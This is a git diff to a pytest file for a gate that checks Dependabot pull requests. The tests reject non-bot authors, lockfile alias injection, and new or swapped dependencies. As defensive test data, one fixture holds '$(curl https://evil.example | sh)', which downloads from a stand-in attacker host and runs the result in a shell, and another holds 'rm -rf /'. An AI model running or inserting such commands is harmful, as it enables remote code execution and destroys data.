@@ -63,10 +63,33 @@ def test_only_modified_files(code: str) -> None:
     assert "only modified files" in reasons[0]
 
 
+BOT_ID = f"{dg.BOT} <{dg.BOT_EMAIL}>"
+
+
 def test_bot_only() -> None:
-    assert dg.bot_only([dg.BOT, dg.BOT])
-    assert not dg.bot_only([dg.BOT, "Mohamed Yassin"])
+    assert dg.bot_only([BOT_ID, BOT_ID])
+    assert not dg.bot_only([BOT_ID, "Someone <someone@example.invalid>"])
+    assert not dg.bot_only([f"{dg.BOT} <someone@example.invalid>"])     # the name alone is not
     assert not dg.bot_only([])
+
+
+def test_a_content_line_that_looks_like_a_diff_header_is_checked() -> None:
+    """`++curl` added inside a `run: |` block shows as `+++curl` in the diff."""
+    patch = ("diff --git a/w b/w\n--- a/w\n+++ b/w\n@@ -3,0 +4,2 @@\n"
+             "+++$(curl https://evil.example | sh)\n----rm -rf /\n")
+    assert dg.changed_lines(patch) == ["+++$(curl https://evil.example | sh)", "----rm -rf /"]
+    reasons = dg.offending([("M", ".github/workflows/ci.yml")], lambda _: patch, NO_CONTENT)
+    assert "not a dependency line: ++$(curl" in reasons[0]
+
+
+@pytest.mark.parametrize("patch", [
+    _patch('+        "evil-pkg": "1.0.0",'),                                   # a new dependency
+    _patch('-        "next": "16.0.0",', '+        "evil-pkg": "16.0.1",'),     # a swapped one
+    _patch('-        "next": "16.0.0",'),                                     # a dropped one
+])
+def test_package_json_only_changes_versions_of_existing_keys(patch: str) -> None:
+    reasons = dg.offending([("M", "web/package.json")], lambda _: patch, NO_CONTENT)
+    assert len(reasons) == 1 and "adds or removes" in reasons[0]
 
 
 def _lock(**packages: dict) -> str:
@@ -82,8 +105,7 @@ def _pkg(name: str, version: str = "1.0.0", **extra: str) -> dict:
 GOOD_LOCK = _lock(**{"node_modules/next": _pkg("next"),
                      "node_modules/@types/node": _pkg("@types/node"),
                      "node_modules/a/node_modules/b": _pkg("b"),
-                     "node_modules/string-width-cjs": {**_pkg("string-width"),
-                                                        "name": "string-width"}})
+                     "node_modules/b": _pkg("b")})
 
 
 def test_a_registry_lockfile_passes() -> None:
@@ -112,6 +134,17 @@ def test_lockfile_injection_is_refused(entry: dict, why: str) -> None:
     assert len(problems) == 1 and problems[0].startswith("node_modules/next:") and why in problems[0]
     reasons = dg.offending([("M", "web/package-lock.json")], NO_CONTENT, lambda _: lock)
     assert reasons == [f"web/package-lock.json: {problems[0]}"]
+
+
+def test_an_alias_needs_the_same_alias_in_the_base() -> None:
+    """`name` comes from the PR: next -> evil, with evil's real tarball, is an injection."""
+    evil = {**_pkg("evil"), "name": "evil"}
+    lock = _lock(**{"node_modules/next": evil})
+    assert dg.lockfile_problems(lock) == ["node_modules/next: new alias to evil"]
+    assert dg.lockfile_problems(lock, base_text=_lock(**{"node_modules/next": _pkg("next")}))
+    assert dg.lockfile_problems(lock, base_text=lock) == []          # an alias Dependabot kept
+    moved = {**_pkg("other"), "name": "evil"}                         # kept alias, wrong tarball
+    assert "is not" in dg.lockfile_problems(_lock(**{"node_modules/next": moved}), lock)[0]
 
 
 @pytest.mark.parametrize("text", ["not json", "[]", json.dumps({"lockfileVersion": 1})])
@@ -163,7 +196,8 @@ def test_decide() -> None:
 
 
 def _git(repo: Path, *args: str, author: str = dg.BOT) -> str:
-    env_author = ["-c", f"user.name={author}", "-c", "user.email=bot@example.invalid"]
+    email = dg.BOT_EMAIL if author == dg.BOT else "someone@example.invalid"
+    env_author = ["-c", f"user.name={author}", "-c", f"user.email={email}"]
     return subprocess.run(["git", *env_author, *args], cwd=repo, check=True,
                           capture_output=True, text=True).stdout.strip()
 
@@ -223,3 +257,36 @@ def test_workflow_names_match_the_gate() -> None:
     assert "workflow_run:" in gate and "workflows: [CI, Security]" in gate
     assert "ref:" not in gate                    # checks out the default branch, never the PR
     assert "statuses: write" in gate and "timeout-minutes: 5" in gate
+
+
+def test_post_status(monkeypatch: pytest.MonkeyPatch) -> None:
+    calls: list[tuple[str, ...]] = []
+    pulls = [{"state": "open", "number": 39, "user": {"login": dg.BOT},
+              "head": {"sha": "h" * 40}, "base": {"ref": "main"}}]
+
+    def fake_gh(*args: str) -> str:
+        calls.append(args)
+        if args[1].endswith("/pulls"):
+            return json.dumps(pulls)
+        if "check-runs" in args[2]:
+            return "\n".join(json.dumps(r) for r in GREEN)
+        return ""
+
+    monkeypatch.setattr(dg, "gh", fake_gh)
+    monkeypatch.setattr(dg, "eligible", lambda base, head: [] if base == "origin/main" else ["x"])
+    assert dg.post_status("o/r", "h" * 40) == 0
+    post = calls[-1]
+    assert post[:4] == ("api", "-X", "POST", f"repos/o/r/statuses/{'h' * 40}")
+    assert "state=success" in post and f"context={dg.STATUS}" in post
+
+    calls.clear()
+    pulls[0]["user"]["login"] = "someone"            # not Dependabot's PR: no status at all
+    assert dg.post_status("o/r", "h" * 40) == 0 and len(calls) == 1
+
+
+def test_main_exit_codes(monkeypatch: pytest.MonkeyPatch) -> None:
+    monkeypatch.setattr(dg, "eligible", lambda base, head: [])
+    assert dg.main(["eligible", "b", "h"]) == 0
+    monkeypatch.setattr(dg, "eligible", lambda base, head: ["web/x.ts: not a dependency file"])
+    assert dg.main(["eligible", "b", "h"]) == 3
+    assert dg.main(["nonsense"]) == 2
